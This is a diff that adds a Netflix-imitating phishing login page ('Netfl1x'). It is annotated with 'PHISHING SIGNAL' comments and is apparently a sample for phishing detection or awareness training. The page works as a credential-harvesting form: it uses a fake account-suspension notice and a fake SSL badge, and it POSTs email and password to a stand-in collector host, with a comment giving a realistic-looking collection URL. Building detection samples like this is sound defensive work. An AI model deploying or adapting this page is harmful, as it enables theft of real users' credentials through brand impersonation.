@@ -1,0 +1,85 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8"/>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <!-- PHISHING SIGNAL: Title mimics Netflix -->
+  <title>Netfl1x - Watch TV Shows Online, Watch Movies Online</title>
+  <style>
+    *{box-sizing:border-box;margin:0;padding:0;}
+    body{font-family:'Netflix Sans',Arial,Helvetica,sans-serif;background:#000;color:#fff;min-height:100vh;display:flex;flex-direction:column;}
+    /* PHISHING SIGNAL: Background mimics Netflix hero image style */
+    .hero{background:linear-gradient(to bottom,rgba(0,0,0,.7) 0%,rgba(0,0,0,.3) 50%,rgba(0,0,0,.7) 100%),url('') center/cover no-repeat,#1a1a1a;flex:1;display:flex;flex-direction:column;}
+    nav{display:flex;justify-content:space-between;align-items:center;padding:20px 40px;}
+    /* PHISHING SIGNAL: Lookalike Netflix logo in red */
+    .nf-logo{font-size:32px;font-weight:900;color:#e50914;letter-spacing:-1px;font-style:italic;}
+    .btn-signin-nav{background:#e50914;color:#fff;border:none;border-radius:4px;padding:8px 16px;font-size:14px;font-weight:600;cursor:pointer;}
+    .hero-center{flex:1;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:60px 20px;}
+    .hero-center h1{font-size:48px;font-weight:700;text-align:center;margin-bottom:12px;text-shadow:2px 2px 4px rgba(0,0,0,.8);}
+    .hero-center h2{font-size:22px;font-weight:400;text-align:center;margin-bottom:28px;text-shadow:1px 1px 3px rgba(0,0,0,.8);}
+    /* PHISHING SIGNAL: Urgency banner */
+    .urgency{background:rgba(229,9,20,.15);border:1px solid #e50914;border-radius:4px;padding:10px 16px;font-size:14px;color:#ff6b6b;margin-bottom:18px;text-align:center;max-width:440px;width:100%;}
+    /* PHISHING SIGNAL: form POSTs credentials to attacker domain */
+    .login-form{background:rgba(0,0,0,.75);border-radius:4px;padding:40px 48px;width:100%;max-width:440px;}
+    .login-form h3{font-size:26px;font-weight:700;margin-bottom:24px;}
+    .form-input{width:100%;padding:16px;background:#333;border:none;border-radius:4px;font-size:16px;color:#fff;outline:none;margin-bottom:16px;}
+    .form-input::placeholder{color:#8c8c8c;}
+    .form-input:focus{background:#454545;box-shadow:inset 0 0 0 2px #e50914;}
+    .btn-submit{width:100%;background:#e50914;color:#fff;border:none;border-radius:4px;padding:16px;font-size:16px;font-weight:700;cursor:pointer;margin-bottom:12px;}
+    .btn-submit:hover{background:#c40812;}
+    .or-divider{display:flex;align-items:center;gap:10px;margin:12px 0;font-size:14px;color:#737373;}
+    .or-divider::before,.or-divider::after{content:'';flex:1;border-top:1px solid #737373;}
+    .btn-code{width:100%;background:#333;color:#fff;border:none;border-radius:4px;padding:14px;font-size:14px;cursor:pointer;margin-bottom:16px;}
+    .form-footer{font-size:13px;color:#737373;}
+    .form-footer a{color:#fff;text-decoration:none;} .form-footer a:hover{text-decoration:underline;}
+    .remember{display:flex;align-items:center;gap:8px;font-size:13px;color:#b3b3b3;margin-bottom:16px;}
+    /* PHISHING SIGNAL: Fake SSL badge */
+    .ssl-badge{font-size:11px;color:#737373;text-align:center;margin-top:16px;}
+    footer{background:#000;border-top:1px solid #333;padding:40px;font-size:13px;color:#737373;}
+    footer a{color:#737373;text-decoration:none;margin-right:16px;margin-bottom:8px;display:inline-block;}
+    footer a:hover{text-decoration:underline;}
+  </style>
+</head>
+<body>
+  <div class="hero">
+    <nav>
+      <!-- PHISHING SIGNAL: Lookalike brand "Netfl1x" -->
+      <div class="nf-logo">NETFL<span style="color:#fff">1</span>X</div>
+      <button class="btn-signin-nav">Sign In</button>
+    </nav>
+    <div class="hero-center">
+      <!-- PHISHING SIGNAL: Urgency copy to pressure user -->
+      <div class="urgency">⚠️ Your Netfl1x membership has been suspended. Please verify your payment details.</div>
+      <!--
+        PHISHING SIGNAL: Credentials sent to attacker-controlled endpoint
+        Real phishing: action="https://netfl1x-account.com.billing-verify.ru/collect"
+      -->
+      <div class="login-form">
+        <h3>Sign In</h3>
+        <form action="https://phishing-collector.example.invalid/nf-grab" method="POST">
+          <input class="form-input" type="text" name="email" placeholder="Email or phone number" autocomplete="off"/>
+          <input class="form-input" type="password" name="password" placeholder="Password" autocomplete="off"/>
+          <!-- PHISHING SIGNAL: Hidden tracker -->
+          <input type="hidden" name="campaign_id" value="nf_spoof_2024_v6"/>
+          <label class="remember"><input type="checkbox" checked/> Remember me</label>
+          <button class="btn-submit" type="submit">Sign In</button>
+          <div class="or-divider">OR</div>
+          <button class="btn-code" type="button">Use a sign-in code</button>
+          <div class="form-footer">
+            <a href="#">Forgot password?</a><br/><br/>
+            New to Netfl1x? <a href="#">Sign up now</a><br/><br/>
+            This page is protected by Google reCAPTCHA to ensure you're not a bot.
+          </div>
+        </form>
+        <!-- PHISHING SIGNAL: Fake security assurance -->
+        <div class="ssl-badge">🔒 256-bit SSL · Encrypted Connection · Verified by DigiCert</div>
+      </div>
+    </div>
+  </div>
+  <footer>
+    <a href="#">FAQ</a><a href="#">Help Centre</a><a href="#">Account</a><a href="#">Media Centre</a>
+    <a href="#">Privacy</a><a href="#">Terms of Use</a><a href="#">Cookie Preferences</a><br/><br/>
+    Netfl1x International — © 2024
+  </footer>
+</body>
+</html>
